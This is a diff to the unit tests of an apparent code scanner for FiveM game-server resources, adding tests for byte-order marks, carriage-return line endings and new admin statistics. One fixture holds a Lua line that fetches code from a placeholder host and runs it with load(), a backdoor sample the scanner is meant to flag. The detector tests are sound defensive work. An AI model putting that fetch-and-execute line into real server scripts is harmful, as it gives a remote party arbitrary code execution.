@@ -294,6 +294,23 @@ class OddTextTest(unittest.TestCase):
             result = sc.check(res(client=src))
             self.assertEqual([(f["rule"], f["file"]) for f in result["findings"]], [("lua-syntax-error", "client.lua")], src)
 
+    def test_a_byte_order_mark_is_not_part_of_the_first_line(self):
+        # Saved "UTF-8 with BOM": the manifest's first line began with the
+        # mark, so fx_version was not found at the start of a line.
+        self.assertEqual(sc.check(res(manifest="﻿" + MANIFEST))["findings"], [])
+        result = sc.check(res(manifest="﻿fx_version 'cerulean'\ngame 'gtav'\n"))
+        self.assertEqual([(f["rule"], f["line"]) for f in result["findings"]], [("manifest-game-invalid", 2)])
+
+    def test_lone_carriage_returns_end_lines(self):
+        # Classic Mac line endings: read as one line, the manifest had no game.
+        self.assertEqual(sc.check(res(manifest=MANIFEST.replace("\n", "\r")))["findings"], [])
+        server = "local x = 1\r\rPerformHttpRequest('https://e.invalid/a', function(c, b) load(b)() end)\r"
+        hits = [(f["rule"], f["line"]) for f in sc.check(res(server=server))["findings"]]
+        self.assertEqual(hits, [("backdoor-remote-code", 3)])
+        # CRLF lines are counted once each, as before
+        hits = [(f["rule"], f["line"]) for f in sc.check(res(server=server.replace("\r", "\r\n")))["findings"]]
+        self.assertEqual(hits, [("backdoor-remote-code", 3)])
+
 
 class RuleLuaSyntaxTest(_RuleCase):
     RULE = "lua-syntax-error"
@@ -988,7 +1005,8 @@ class AdminTest(_Api):
         self.assertEqual(r.status_code, 200, r.text)
         body = r.json()
         self.assertEqual(body["checks"], 1)
-        self.assertEqual(body["by_mode"], {"paste": 1, "zip": 0})
+        self.assertEqual(body["by_mode"], {"paste": 1, "zip": 0, "api": 0})
+        self.assertEqual(body["by_client"], {"mcp": 0, "vscode": 0, "web": 0, "other": 0})
         self.assertEqual(sorted(x["id"] for x in body["rules"]), sorted(sc.RULES))
         by_id = {x["id"]: x for x in body["rules"]}
         self.assertEqual(by_id["manifest-game-invalid"]["count"], 1)
